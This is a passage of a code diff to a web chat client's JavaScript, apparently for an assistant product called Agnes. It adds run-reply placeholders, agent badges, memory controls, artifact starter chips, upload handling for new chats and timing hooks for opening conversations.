     window.history.replaceState({}, "", url.toString());
     return id;
   } catch (_) {
@@ -3131,11 +5050,34 @@ function _noteIncomingActivity() {
  * "has this conversation started", not "does a session row exist" — so the
  * header is driven from here too, and a session with no turns keeps the
  * empty-state layout it had before the switch. */
+/** The composer's invitation inside a conversation a SCHEDULE started: the
+ *  instance-wide one ("Ask how to get Agnes set up…" for an admin mid-setup,
+ *  else "Ask a question…") reads as if the reader opened a fresh chat, when
+ *  they came to reply to a run — often to answer the question it asked.
+ *  Every other conversation gets the page's own placeholder back. */
+function _syncComposerForRun(meta) {
+  const ta = $("chat-input");
+  if (!ta) return;
+  const scheduled = !!(meta && meta.unattended);
+  if (scheduled) {
+    if (!("runPlaceholderSaved" in ta.dataset)) ta.dataset.runPlaceholderSaved = ta.placeholder;
+    ta.placeholder = meta.agent_name ? `Reply to ${meta.agent_name}…` : "Reply…";
+  } else if ("runPlaceholderSaved" in ta.dataset) {
+    ta.placeholder = ta.dataset.runPlaceholderSaved;
+    delete ta.dataset.runPlaceholderSaved;
+  }
+}
+
 function _markConversationStarted() {
+  _settleMemoryChoice();
   _sessionHasTurns = true;
   _sessionEmptyConfirmed = false;
+  _syncMemoryControl();
+  // A started conversation offers no starter chips (issue #2983).
+  _syncArtifactStarterChips(null);
   _syncAgentIdentity();
   const meta = _sessionsCache.find(s => s.id === currentChatId);
+  _syncComposerForRun(meta);
   setThreadTitle(meta && meta.title ? meta.title : "Untitled chat");
   // #1914: the moment a conversation has a turn is the moment it deserves a
   // refreshable URL. Reads `currentChatId` rather than taking a parameter —
@@ -3148,8 +5090,14 @@ function _markConversationStarted() {
  * no thread chrome for a transcript that does not exist yet. */
 function _markConversationNotStarted() {
   _sessionHasTurns = false;
+  _syncMemoryControl();
+  _syncComposerForRun(null);
   _syncAgentIdentity();
   setThreadTitle(null);
+  // The empty state comes back whole: a Discuss conversation whose first
+  // send never started gets the Editor's suggested questions again (issue
+  // #2983) — `_markConversationStarted` cleared them before the send.
+  _syncArtifactStarterChips(_sessionsCache.find(s => s.id === currentChatId) || null);
 }
 
 /** The name to show for an agent. User-authored, so every caller writes it
@@ -3207,13 +5155,53 @@ function _syncAgentIdentity() {
   // here is the THREAD badge, which is a different job: it carries the binding
   // for the life of a conversation, once the hero is off screen.
   _renderAgentHero();
+  _syncMemoryControl();
   const badge = $("chat-thread-agent");
   if (!badge) return;
+  if (_boundDiscussMeta()) {
+    badge.textContent = ARTIFACT_BOUND_AGENT_LABEL;
+    badge.title = "This conversation answers from the artifact's own instructions";
+    badge.hidden = false;
+    badge.classList.remove("is-plain", "is-gone");
+    return;
+  }
   const agent = _namedAgentForSession();
-  // Withheld for the default agent: that is the plain chat, and badging the
-  // ordinary case is how a badge stops being read.
-  badge.textContent = agent ? _agentLabel(agent) : "";
-  badge.hidden = !agent;
+  const name = _agentLabel(agent);
+
+  // The DEFAULT agent is named here too. It used to be the one
+  // conversation that said nothing about who was answering, on the reasoning
+  // that badging the ordinary case is how a badge stops being read — sound,
+  // and it produced a product where most conversations had no visible author
+  // at all. The fix is not to make the common case louder but to give it its
+  // own register: a neutral glyph and the instance's name, against the agent
+  // accent and a monogram for one you built. See agent_mark.css.
+  const meta = _sessionsCache.find(s => s.id === currentChatId);
+  badge.textContent = "";
+  // Cleared on EVERY pass, not only in the branch that sets them: switching
+  // from a removed agent's conversation into one the fallback below handles
+  // would otherwise leave that conversation wearing `is-gone`.
+  badge.classList.remove("is-plain", "is-gone");
+  if (meta && window.agentMark) {
+    // `register` rather than `el` here: the list wants an empty tile to keep
+    // its left edge straight, but a CHIP with nothing to say is hidden
+    // outright below, and an invisible box inside it is just litter.
+    if (window.agentMark.register(meta)) badge.appendChild(window.agentMark.el(meta));
+    const who = window.agentMark.label(meta, window.agentMark.brand());
+    // textContent, not a template into innerHTML: the name is user-authored.
+    badge.appendChild(document.createTextNode(who));
+    badge.title = meta.agent_deleted
+      ? `${meta.agent_name} has been removed — this is what it answered before it was`
+      : `This conversation runs as ${who} — start a new chat to talk to someone else`;
+    badge.hidden = !who;
+    badge.classList.toggle("is-plain", !!meta.agent_is_default);
+    badge.classList.toggle("is-gone", !!meta.agent_deleted);
+  } else {
+    // No cached row yet (a session opened before the list settled): fall back
+    // to the named-agent path this had before, which at worst says nothing.
+    badge.textContent = name;
+    badge.title = agent ? `This conversation runs as ${name} — start a new chat to talk to someone else` : "";
+    badge.hidden = !agent;
+  }
 }
 
 /** The caller's named agents, most recently talked to first.
@@ -3371,6 +5359,7 @@ function _renderAgentSelectMenu(filter) {
       _pendingAgentId = a.is_default ? null : a.id;
       _pendingAgentPicked = true;
       _syncAgentSelect();
+      _syncMemoryControl();
       _renderAgentHero({ animate: true });
     };
     li.addEventListener("click", choose);
@@ -3390,6 +5379,11 @@ function _syncAgentSelect() {
   const wrap = $("chat-agent-select");
   const label = $("chat-agent-select-label");
   if (!wrap || !label) return;
+  if (_boundDiscussMeta()) {
+    _closeAgentSelect();
+    wrap.hidden = true;
+    return;
+  }
   // ALWAYS rendered — this element is the page's identity as well as its
   // control, and the identity is true whether or not there is an alternative.
   // It used to hide itself below two agents, which was right while "who" and
@@ -3452,6 +5446,7 @@ function _selectedAgent() {
  *  agent the cache cannot resolve reads as "different", which fails towards
  *  honouring the explicit pick rather than silently sending elsewhere. */
 function _pendingPickChangesAgent() {
+  if (_boundDiscussMeta()) return false;
   if (!_pendingAgentPicked) return false;
   const bound = _agentById(_currentAgentId);
   return ((bound && bound.slug) || null) !== (_pendingAgentSlug || null);
@@ -4127,7 +6122,7 @@ function _submitFailureNotice(err) {
     // dialogs, not red in one and amber in the other.
     tone: cause === UNREACHABLE ? "error" : requestErrorTone(status, code),
     // Only the cap names anything: it is the one refusal whose next step
-    // ("delete one") needs to say WHICH.
+    // ("wait for one, or delete it") needs to say WHICH.
     items: code === "concurrency_cap" ? _openConversationTitles(detail && detail.sessions) : [],
   };
 }
@@ -4189,20 +6184,54 @@ async function _releaseEmptyCurrentSession() {
   }
 }
 
-async function newChat(agentSlug, artifactId) {
+function _chipsThatFollowANewChat() {
+  if (!currentChatId || _sessionHasTurns || !_sessionEmptyConfirmed) return [];
+  return ChatAttachments.readyUploads().filter((item) => item.uploadChatId === currentChatId);
+}
+
+async function _followersStillUploaded(followerIds) {
+  if (!followerIds.length) return followerIds;
+  try {
+    const listed = await api("/api/chat/uploads");
+    const known = new Set((listed || []).map((row) => row.id));
+    return followerIds.filter((id) => known.has(id));
+  } catch (_err) {
+    return followerIds;
+  }
+}
+
+async function newChat(agentSlug, artifactId, { ask = false, attachUploadIds = [], onAttached = null } = {}) {
+  _flushUserNoteDismissals();
   await _releaseEmptyCurrentSession();
+  const following = _chipsThatFollowANewChat();
   const body = { surface: "web" };
   if (agentSlug) body.agent_slug = agentSlug;
+  if (_memoryOffForNewChat(agentSlug, artifactId)) body.memory_off = true;
   if (artifactId) {
     // Seeds a normal, full-tool session that knows which artifact it is
     // about — see `_takeArtifactIdFromUrl` and `app/chat/profile_context.py`.
     body.profile = "artifact-discuss";
-    body.profile_context = { artifact_id: artifactId };
+    body.profile_context = ask ? { artifact_id: artifactId, ask: true } : { artifact_id: artifactId };
   }
-  const created = await api("/api/chat/sessions", {
-    method: "POST",
-    body: JSON.stringify(body),
-  });
+  const followerIds = await _followersStillUploaded(following.map((item) => item.uploadId));
+  let wantedIds = [...new Set([...attachUploadIds, ...followerIds])];
+  let created = null;
+  while (!created) {
+    try {
+      created = await api("/api/chat/sessions", {
+        method: "POST",
+        body: JSON.stringify(wantedIds.length ? { ...body, attach_upload_ids: wantedIds } : body),
+      });
+    } catch (err) {
+      const staleFollower = (err.status === 404 || err.status === 409) && wantedIds.length > attachUploadIds.length;
+      if (!staleFollower) throw err;
+      wantedIds = attachUploadIds;
+    }
+  }
+  _pendingMemoryOff = false;
+  const attachedIds = created.attached_upload_ids || [];
+  for (const item of following) if (attachedIds.includes(item.uploadId)) item.uploadChatId = created.id;
+  if (onAttached) onAttached(created.id, attachedIds);
   // Reset the thread title — a brand-new session has no real title
   // yet, so the empty-state should show the capability panel and not
   // a stale label from the previous conversation.
@@ -4231,8 +6260,15 @@ async function newChat(agentSlug, artifactId) {
     paused: false,
     status: null,
     subject: created.subject || null,
+    artifact_chat: created.artifact_chat || null,
+    memory_off: created.memory_off === true,
+    agent_is_default: _isDefaultAgentSlug(agentSlug),
   });
+  // A pending `chat_new` is this create's; the open below claims it.
+  _journeyTag("chat_new", "opening");
   openSession(created.id, created.ws_url);
+  // `openSession` claimed `chat_new` for this generation before its first await.
+  const openGen = _openGeneration;
   // …and show the landing NOW. The session has nothing in it by construction,
   // so what it opens onto is known here, while `loadAndRenderHistory` (started
   // by the call above) shows it only once its fetch returns — the panel it has
@@ -4250,7 +6286,13 @@ async function newChat(agentSlug, artifactId) {
   // way (it never rejects), and after the first paint it is already resolved.
   await _agentsLoaded;
   const agent = _agentById(created.agent_id);
-  if (!(agent && agent.greeting)) showCapabilities();
+  if (!(agent && agent.greeting)) {
+    showCapabilities();
+    // The landing IS the new conversation, usable now: `chat_new` ends when
+    // it paints, not after the history fetch that re-derives it. A greeting
+    // agent is ready only once its greeting renders — the history path ends it.
+    _journeyEndAfterPaint("chat_new", openGen);
+  }
   // The session is already open at this point (claimed above by
   // `openSession`) — a sidebar refresh failure here must not reject
   // `newChat`, or a caller awaiting it (the `/chat?artifact=` deep link)
@@ -4261,6 +6303,11 @@ async function newChat(agentSlug, artifactId) {
   } catch (err) {
     console.warn("chat: sidebar refresh failed after opening new session", err);
   }
+  // The session this call created — NOT `currentChatId`, which the reader
+  // may have re-pointed during the two awaits above. A caller that wants to
+  // act on the new conversation (the `/chat?artifact=` prefill) pins to this.
+  _syncMemoryControl();
+  return created.id;
 }
 
 /** A chat_id for an upload that may fire before any session exists (paste,
@@ -4305,6 +6352,10 @@ async function _ensureUploadChatId() {
  *  moment a render wipes the panel and set again only by a fetch that
  *  succeeded, so a failed or superseded load can never pass for "unchanged". */
 let _renderedHistory = { chatId: null, fingerprint: null };
+//: Which conversation's history the last successful fetch was for — the only
+//: proof that "no turns" means no turns. `_sessionHasTurns` starts out false
+//: on a switch, so before this equals `currentChatId` it is not evidence.
+let _historyLoadedFor = null;
 
 /** A cheap identity for one `/messages` payload: message ids, roles, a digest
  *  of each body and the tool-call counts, in order. Notices a turn that landed
@@ -4320,6 +6371,7 @@ function _historyFingerprint(history) {
       m.role,
       _fnv1a(m.content || ""),
       Array.isArray(m.tool_calls) ? m.tool_calls.length : 0,
+      Array.isArray(m.files) ? m.files.map(f => `${f.path}:${f.size_bytes}`).join("|") : "",
     ]),
   );
 }
@@ -4407,6 +6459,8 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
   // draw — see `_openGeneration`.
   const gen = _openGeneration;
   $("chat-messages").innerHTML = "";
+  _flushUserNoteDismissals();
+  _resetUserNoteIndex();
   _endToolGroup();
   clearThinkingPlaceholder();
   // The reader just clicked a different conversation and nothing has told
@@ -4425,6 +6479,7 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
   // Nothing trustworthy is on screen from here until the fetch below lands —
   // `reconcileHistory` must not take a failed or half-done load for a render.
   _renderedHistory = { chatId: null, fingerprint: null };
+  _historyLoadedFor = null;
   // The wipe above detached every card, so the per-turn maps are now holding
   // nodes that are no longer on screen. That was already harmless for the
   // result frames (renderToolCallEnd would update a detached node nobody can
@@ -4454,6 +6509,7 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
     // This payload is what the rest of the function draws — the identity
     // `reconcileHistory` compares its own fetch against.
     _renderedHistory = { chatId, fingerprint: _historyFingerprint(history) };
+    _historyLoadedFor = chatId;
   } catch (err) {
     if (gen !== _openGeneration) return { ok: true, error: null, count: 0, superseded: true };
     // The skeleton promised a transcript was on its way; a failed fetch has
@@ -4493,6 +6549,7 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
     // genuinely has nothing in it, which is the only state
     // `_releaseEmptyCurrentSession` may archive.
     _sessionEmptyConfirmed = true;
+    _adoptSessionMemoryChoice();
     // A conversation with an agent opens with that agent introducing itself —
     // the `greeting` its owner authored in the builder (agents.greeting, v110),
     // which until now was only ever shown in the builder's preview bubble.
@@ -4513,6 +6570,10 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
     // would be the same clobber `_openGeneration` guards everywhere else.
     if (gen !== _openGeneration) return { ok: true, error: null, count: 0, superseded: true };
     if (switching) _clearHistoryLoading();
+    // Proven empty: an artifact discussion offers the Editor's suggested
+    // questions (issue #2983) — by this proof, never by the title, since a
+    // rename does not need a turn.
+    _syncArtifactStarterChips(_sessionsCache.find(s => s.id === chatId) || null);
     const agent = _agentById(_currentAgentId);
     if (agent && agent.greeting) {
       hideCapabilities();
@@ -4546,6 +6607,9 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
         }
       }
     }
+    // The artifacts strip, from the same payload the live turn would have
+    // stamped it from (the last assistant row carries the server's list).
+    _syncArtifactsStrip(_artifactsFromHistory(history));
     // A reload must end in the same state as the live turn: the follow-up
     // chips belong under the newest assistant answer — and only while it is
     // still the conversation's tail. A user message after it means the
@@ -4582,6 +6646,11 @@ async function loadAndRenderHistory(chatId, { prefetched = null, switching = fal
   // (not maybeScrollToBottom): this is a fresh render, so there is no reading
   // position to protect, and the container's scrollTop is 0 either way.
   if (history.length > 0) scrollToLatestMessage();
+  // The transcript was just redrawn from what is persisted, which carries no
+  // file chips: the session-files module puts them back on the answers. Here,
+  // not in openSession, because a reconcile and a `full_refresh` redraw the
+  // transcript through this same function.
+  document.dispatchEvent(new CustomEvent("agnes:history-rendered", { detail: { chatId } }));
   // TEAG-126: what the reload's OWN persisted tail says the last user turn
   // was — `null` when there is none. Informational: the bounded page cannot
   // decide whether a submit landed (past 500 rows its tail is not the
@@ -4641,6 +6710,7 @@ function _clearInaccessibleRestore() {
   if (ws) { ws.close(); ws = null; }
   currentChatId = null;
   _syncSubjectLine(null);
+  _syncArtifactsStrip(null);
   ChatAttachments.setChatId(currentChatId);
   window.agnesSessionStatus?.setCurrent(null);
   _syncSessionUrl(null);
@@ -4729,7 +6799,10 @@ async function openSession(chatId, wsUrlOverride, { restoring = false, reconnect
   // Claim this open. Every await below is followed by a check that we are
   // still the newest one; a superseded call returns without touching the
   // transcript, `currentChatId` or `ws`.
+  _userNotesOnConversationChange(chatId, currentChatId);
   const openGen = ++_openGeneration;
+  _journeyClaimOpen(openGen);
+  const prevSock = ws;
   if (ws) { ws.close(); ws = null; }
   // History and replay are one source or the other, never both — and this
   // function ALWAYS reloads history (`loadAndRenderHistory` below, which wipes
@@ -4780,6 +6853,9 @@ async function openSession(chatId, wsUrlOverride, { restoring = false, reconnect
   // every time the socket drops, and closing on those took the panel away
   // mid-read on a reconnect the reader never saw.
   if (_switchingSession) closeCitationPanel(false);
+  // A composer held for the conversation being left must not stay locked in
+  // the next one; the held submit notices the switch and sends nothing.
+  if (_switchingSession) _releaseComposer($("chat-input"), null);
   // The retry budget belongs to a conversation, the way kai-chat's lives in
   // one chat instance's hook state: a different conversation starts fresh,
   // and a reconnect of THIS one (currentChatId already equals chatId) keeps
@@ -4826,6 +6902,9 @@ async function openSession(chatId, wsUrlOverride, { restoring = false, reconnect
   setThreadTitle(meta && meta.title ? meta.title : null);
   // What it is about ("Discussing: <title> (vN)"), from the same cached row.
   _syncSubjectLine(meta && meta.subject);
+  // The artifacts strip belongs to the history about to load; an opened
+  // conversation starts with none rather than the previous one's.
+  _syncArtifactsStrip(null);
   // Who this conversation runs as. Read from the sidebar row (agent_id is
   // projected by GET /api/chat/sessions) rather than a per-open round-trip;
   // newChat() puts the created row into that cache before calling us, so a
@@ -4835,6 +6914,13 @@ async function openSession(chatId, wsUrlOverride, { restoring = false, reconnect
   // Only a genuinely different conversation starts out "no turns yet";
   // loadAndRenderHistory raises the flag again if this one has messages.
   if (_switchingSession) _sessionHasTurns = false;
+  // The Editor's suggested questions (issue #2983), for a conversation with
+  // no turns yet. A re-open of the same conversation already knows whether
+  // it has any (the flag above is untouched) and draws or clears them now; a
+  // switch cannot know until the history fetch below answers, so it clears
+  // them and leaves the answer to `loadAndRenderHistory` — its empty branch
+  // draws them, `_markConversationStarted` clears them.
+  _syncArtifactStarterChips(_switchingSession ? null : meta);
   // ...and nothing is known about the new conversation's emptiness until its
   // history request answers. Cleared on EVERY open, switch or not: a
   // `full_refresh` re-opens the same conversation and its fetch can fail too.
@@ -4860,6 +6946,16 @@ async function openSession(chatId, wsUrlOverride, { restoring = false, reconnect
   // they can ask.
   const hydrated = await loadAndRenderHistory(chatId, { switching: _switchingSession });
   if (openGen !== _openGeneration) return;   // superseded while fetching
+  // The history is on the page (or, for a fresh row, the empty landing): the
+  // end of `chat_open` / `chat_new` once it paints. A failed load is no
+  // conversation opened, so it cancels them instead.
+  if (hydrated.ok) {
+    _journeyEndAfterPaint("chat_open", openGen);
+    _journeyEndAfterPaint("chat_new", openGen);
+  } else {
+    _journeyCancel("chat_open", openGen);
+    _journeyCancel("chat_new", openGen);
+  }
   // A restore whose history fetch failed has nothing to show and no honest
   // fallback: the id may be gone, archived, or someone else's. Say that,
   // rather than dropping the reader on the "Ask anything" hero with the
@@ -4973,6 +7069,12 @@ async function openSession(chatId, wsUrlOverride, { restoring = false, reconnect
   // THIS socket, captured for the handlers below: `ws` is a module global that
   // the next open — or any deliberate close — reassigns out from under them.
   const sock = ws;
+  _journeySocketChat.set(sock, chatId);
+  // A reopen of the same conversation (a reconnect after a drop) is where a
+  // submitted turn's answer now arrives: its first-token wait moves over.
+  if (prevSock && _journeySocketChat.get(prevSock) === chatId) {
+    _journeyRetag("chat_first_token", prevSock, sock);
+  }
   sock.onmessage = (ev) => handleFrame(JSON.parse(ev.data));
   sock.onclose = (ev) => {
     // Only the socket that is STILL the current one may act here. `close()`
@@ -5049,6 +7151,7 @@ function handleFrame(frame) {
   // server is alive: a late `runner_ready`, another turn's tokens or a
   // co-driver's frames say nothing about THIS submit (Devin Review on
   // #2701; clearing on them lost the draft when the failure came later).
+  if (_HINT_ENDING_FRAME_TYPES.has(frame.type)) clearActivityHint();
   switch (frame.type) {
     case "ready":
     case "runner_ready":
@@ -5125,21 +7228,25 @@ function handleFrame(frame) {
       break;
     }
     case "user_message_nack":
-      // A refusal (sender limit) that names its submit: the manager's own
-      // error frame carries the sentence, this only ends the tracking.
-      _settlePendingSubmit(currentChatId, frame.client_msg_id);
+      _handleUserMessageNack(frame);
       break;
     case "token":
       _noteIncomingActivity();
       appendToken(frame.text);
+      break;
+    case "activity":
+      _noteIncomingActivity();
+      if (frame.kind === "tool_input") _sealStreamingSegment();
+      noteActivityHint(frame);
+      setTurnInFlight(true);
       break;
     case "tool_call":
       _noteIncomingActivity();
       // Data-app preview/refresh/close/credentials tools drive the split
       // pane instead of the generic "running…" tool block — suppress the
       // usual start-render for them (see handlePreviewDirective below), and
-      // remember the call id so the result frame (which carries no tool name)
-      // can be recognized as a preview result.
+      // remember the call id so a result frame from before results named
+      // their tool can still be recognized as a preview result.
       if (_isPreviewTool(frame.tool)) {
         if (frame.tool_use_id) _previewToolCallIds.set(frame.tool_use_id, _bareToolName(frame.tool));
         clearThinkingPlaceholder();
@@ -5151,6 +7258,7 @@ function handleFrame(frame) {
         _sealStreamingSegment();
         break;
       }
+      if (_userNoteToolCall(frame)) break;
       if (frame.tool === "AskUserQuestion") {
         // The question card (question_request frame) IS this tool's UI —
         // the generic "running…" block would just duplicate it. Its
@@ -5170,6 +7278,7 @@ function handleFrame(frame) {
       // an enveloped directive used to miss it and render the "Preview
       // unavailable." fallback — twice per turn (refresh + credentials),
       // with the shareable URL dropped on the floor.
+      if (_userNoteToolResult(frame)) break;
       const result = _unwrapPreviewToolResult(frame.result);
       if (_isPreviewDirective(result)) {
         handlePreviewDirective(result);
@@ -5177,13 +7286,15 @@ function handleFrame(frame) {
         break;
       }
       // A preview tool whose result isn't a directive (a raised error, or the
-      // friendly `data_apps_disabled` payload) — matched by the tracked call id
-      // (tool_result's `frame.tool` is the id, not the name). Without this the
-      // pane spinner runs forever (its tool_call start was suppressed, so
+      // friendly `data_apps_disabled` payload) — matched by the tool name the
+      // result frame carries, or, for an older frame whose `tool` is the call
+      // id, by the id tracked from the suppressed tool_call. Without this the
+      // pane spinner runs forever (the tool_call start was suppressed, so
       // renderToolCallEnd has no card to finish).
-      if (frame.tool_use_id && _previewToolCallIds.has(frame.tool_use_id)) {
-        const erroredTool = _previewToolCallIds.get(frame.tool_use_id);
-        _previewToolCallIds.delete(frame.tool_use_id);
+      const trackedTool = frame.tool_use_id ? _previewToolCallIds.get(frame.tool_use_id) : undefined;
+      if (trackedTool !== undefined || _isPreviewTool(frame.tool)) {
+        if (frame.tool_use_id) _previewToolCallIds.delete(frame.tool_use_id);
+        const erroredTool = trackedTool !== undefined ? trackedTool : _bareToolName(frame.tool);
         // Route by WHICH tool errored, not merely whether a pane is open:
         // the credentials tool drives no pane, so its failure must render
         // inline — otherwise it would clobber a live preview the user is
@@ -5207,6 +7318,7 @@ function handleFrame(frame) {
       // completed-turn signal, for the same reason).
       _wsReconnectAttempts = 0;
       finalizeAssistantMessage(frame);
+      _renderTurnUserNotes();
       break;
     case "session_renamed":
       applySessionRename(frame);
@@ -5223,10 +7335,17 @@ function handleFrame(frame) {
     case "question_resolved":
       resolveQuestionCard(frame);
       break;
+    case "question_answer_refused":
+      reopenQuestionCard(frame);
+      break;
     // The terminal frames below all disarm the long-run notification nudge —
     // a turn that has stopped is no longer worth offering to be pinged about
     // — and collapse this turn's tool-call cards down to their header line.
     case "cancelled":
+      _resetTurnUserNotes();
+      // A turn that stopped before any answer text painted has no first-token
+      // time to report; one that stopped after keeps its mark (see `done`).
+      _journeyCancel("chat_first_token", ws, { unlessMarked: true });
       _flushStreamingTail();
       renderSystemNote("Turn cancelled.", "warn");
       setStatus(`Cancelled tool: ${frame.tool || ""}`, "warn");
@@ -5238,6 +7357,7 @@ function handleFrame(frame) {
       // The runner stopped the turn at the per-turn tool budget — often no
       // assistant_message follows, so without this note the turn just froze
       // with zero explanation (the frame used to be silently dropped).
+      _journeyCancel("chat_first_token", ws, { unlessMarked: true });
       _flushStreamingTail();
       renderSystemNote(
         `Stopped early: this turn hit its tool-call budget${frame.budget ? ` (${frame.budget})` : ""}. Send a message to continue where it left off.`,
@@ -5249,6 +7369,7 @@ function handleFrame(frame) {
       _collapseFinishedToolCalls();
       break;
     case "error": {
+      _journeyCancel("chat_first_token", ws, { unlessMarked: true });
       _flushStreamingTail();
       // TEAG-126 / gap B: an error frame that NAMES a submit is the server's
       // answer to it — `delivery_failed` (an exception `reader_loop` used to
@@ -5259,6 +7380,13 @@ function handleFrame(frame) {
       // it again. An older server's `delivery_failed` carries no id and
       // answers every outstanding submit of the chat.
       const answersSubmit = frame.kind === "delivery_failed" || !!frame.client_msg_id;
+      // A refusal for the message's artifacts (#2983 PR D) takes the whole
+      // submit back — text to the composer, chips re-staged — instead of
+      // marking it "not sent" with a Resend that would carry the same
+      // unreadable reference again.
+      if (answersSubmit && !frame.persisted && /^(artifact|selection_)/.test(String(frame.kind || ""))) {
+        _takeBackRefusedArtifacts(currentChatId, frame.client_msg_id);
+      }
       if (answersSubmit) {
         if (frame.persisted) {
           // The row exists (the hand-off failed after the persist): a retry
@@ -5283,8 +7411,19 @@ function handleFrame(frame) {
       // An older server sends no flag at all, which reads as false and
       // leaves the sentence that tells them to type it.
       const canResume = /human_input_timeout/i.test(String(frame.kind || "")) && frame.resumable === true;
+      if (frame.kind === "companion_access" && _boundDiscussMeta() && window.ArtifactDock) {
+        _renderArtifactChatClosed(frame.reason);
+        setTurnInFlight(false);
+        onboardingNoteTurnEnded();
+        _collapseFinishedToolCalls();
+        break;
+      }
       renderSystemNote(
-        chatErrorCopy(frame.message, frame.kind, { canResume, persisted: !!frame.persisted }),
+        chatErrorCopy(frame.message, frame.kind, {
+          canResume,
+          persisted: !!frame.persisted,
+          retryAfterSeconds: frame.retry_after_seconds,
+        }),
         chatErrorTone(frame.message, frame.kind),
         canResume ? { action: { label: "Continue", onClick: () => submitUserMessage("continue") } } : undefined,
       );
@@ -5308,6 +7447,10 @@ function handleFrame(frame) {
       // an exception — no trailing assistant_message) must not leave the
       // stream pointers armed, or the next turn appends into this bubble.
       _resetStreamingState();
+      _resetTurnUserNotes();
+      // The turn terminator closes `chat_first_token`'s long-task window —
+      // its duration was fixed at the first paint. Never marked = cancelled.
+      _journeyEndAfterPaint("chat_first_token", ws);
       setTurnInFlight(false);
       onboardingNoteTurnEnded();
       _collapseFinishedToolCalls();
@@ -5396,8 +7539,12 @@ function applySessionRename(frame) {
         label.textContent = title;
       }
     }
-    li.title = title;
-    li.setAttribute("aria-label", `Open ${title}`);
+    const link = li.querySelector(".cloud-chat-list-link");
+    if (link) {
+      const describe = (window.agentMark && window.agentMark.describe) || ((_s, t) => t);
+      link.title = describe(cached || {}, title);
+      link.setAttribute("aria-label", link.title);
+    }
     // The row menu's trigger names the conversation in its accessible label.
     // (Its menu ITEMS don't — they're generic verbs inside a panel already
     // scoped to this row — so there is nothing else here to re-label.)
@@ -5797,6 +7944,7 @@ function renderMessage(m) {
   //: after, so the collapse cap can measure a node that is already in the
   //: document.
   const nodes = [];
+  const reloadedNotes = [];
   let primary = null;
   let tailArticle = null;
 
@@ -5826,9 +7974,59 @@ function renderMessage(m) {
   // a text-only chip and the reader's own words, the way the companion page
   // shows it — never the raw fenced block, and never through the Markdown
   // renderer (the quote is author-controlled document text).
+  // A user row that carries the server's attached-artifacts block ("+ →
+  // Artifact", #2983 PR D): the artifacts as text-only chips (title · vN,
+  // the way the composer showed them) and the sender's own words, never the
+  // raw block. (The optimistic echo is drawn from the bare text — a pinned
+  // call — and gets the same chips from `_decorateArtifactChips`.)
+  // The words may themselves be a grounded selection block on a companion
+  // turn, so that parser runs on the remainder.
+  let attachedItems = null;
+  let attachedRest = m.content || "";
+  let attachedFromContent = false;
+  if (m.role === "user" && !parts) {
+    const attached = window.GroundedSelection ? window.GroundedSelection.splitAttached(m.content || "") : null;
+    if (attached) {
+      attachedItems = attached.artifacts;
+      attachedRest = attached.question;
+      attachedFromContent = true;
+    } else if (Array.isArray(m.attached_artifacts) && m.attached_artifacts.length) {
+      // A re-draw of a tracked submit from its bare text (`_markUnsent`):
+      // the chips it carried ride on the row object.
+      attachedItems = m.attached_artifacts;
+    }
+  }
+  let uploadFiles = [];
+  if (m.role === "user" && !parts) {
+    const uploads = ChatAttachments.splitUploadLines(attachedRest);
+    uploadFiles = uploads.files;
+    if (uploadFiles.length) attachedRest = uploads.rest;
+  }
   const grounded =
-    m.role === "user" && !parts && window.GroundedSelection ? window.GroundedSelection.split(m.content || "") : null;
-  if (grounded) {
+    m.role === "user" && !parts && window.GroundedSelection ? window.GroundedSelection.split(attachedRest) : null;
+  if ((attachedItems && window.ChatArtifactPicker) || uploadFiles.length) {
+    const article = createMessageShell({ role: m.role, createdAt: m.created_at });
+    const body = article.querySelector(".msg-body");
+    if (attachedItems && window.ChatArtifactPicker) body.appendChild(_artifactChipsNode(attachedItems));
+    if (uploadFiles.length) body.appendChild(_uploadChipsNode(uploadFiles));
+    if (grounded) {
+      const quote = document.createElement("span");
+      quote.className = "msg-selection-quote";
+      quote.textContent = grounded.quote;
+      body.appendChild(quote);
+    }
+    const questionText = grounded ? grounded.question : attachedRest;
+    if (questionText) {
+      const question = document.createElement("div");
+      question.className = "msg-selection-question";
+      question.textContent = questionText;
+      body.appendChild(question);
+    }
+    if (attachedFromContent || uploadFiles.length) body.appendChild(_originalTextDisclosure(m.content));
+    primary = article;
+    tailArticle = article;
+    nodes.push(article);
+  } else if (grounded) {
     const article = createMessageShell({ role: m.role, createdAt: m.created_at });
     const body = article.querySelector(".msg-body");
     const quote = document.createElement("span");
@@ -5849,6 +8047,7 @@ function renderMessage(m) {
       // markers manager.py stores in place of a real call. Rendering those
       // unconditionally produced `tool: undefined` and an empty fence.
       if (!formatToolCall(tc)) continue;
+      if (_isUserNoteTool(tc.tool)) continue;
       nodes.push(_buildToolCard({ tool: tc.tool, args: tc.args || {}, status: "replayed" }));
     }
   } else {
@@ -5856,6 +8055,10 @@ function renderMessage(m) {
       if (!part) continue;
       if (part.type === "text") {
         pushTextBubble(part.text);
+        continue;
+      }
+      if (part.type === "tool" && _isUserNoteTool(part.tool)) {
+        _collectUserNoteFromPart(part, reloadedNotes);
         continue;
       }
       if (part.type === "tool" && part.tool) {
@@ -5911,6 +8114,10 @@ function renderMessage(m) {
   // DuckDB backend, in which case the thumbs simply don't render.
   if (m.role === "assistant" && m.turn_id) tailArticle.dataset.turnId = m.turn_id;
 
+  if (m.role === "assistant" && Array.isArray(m.files) && m.files.length && window.__agnesAttachFileChipsToBubble) {
+    window.__agnesAttachFileChipsToBubble(tailBubble, currentChatId, m.files);
+  }
+
   // Copy keeps the sources fence — provenance is record, hidden from the eye
   // only (see the note on stripSourcesFence) — but drops the next_actions
   // trailer: suggestions are chrome, and a copied transcript loses nothing
@@ -5953,6 +8160,7 @@ function renderMessage(m) {
   const idCarrier = primary || nodes[0] || null;
   if (m.id && idCarrier && idCarrier.dataset) idCarrier.dataset.messageId = String(m.id);
   for (const node of _groupConsecutiveToolCards(nodes)) $("chat-messages").appendChild(node);
+  _renderReloadedUserNotes(tailBubble, reloadedNotes);
   if (m.role === "assistant") _markLatestAssistant(tailArticle);
   // Measured after insertion, and against the tail article only: the cards
   // and earlier segments are siblings, not part of the answer's height —
@@ -6522,12 +8730,43 @@ function _persistPendingSubmits(chatId) {
       text: p.text || "",
       afterMessageId: p.afterMessageId || null,
       unsent: !!p.unsent,
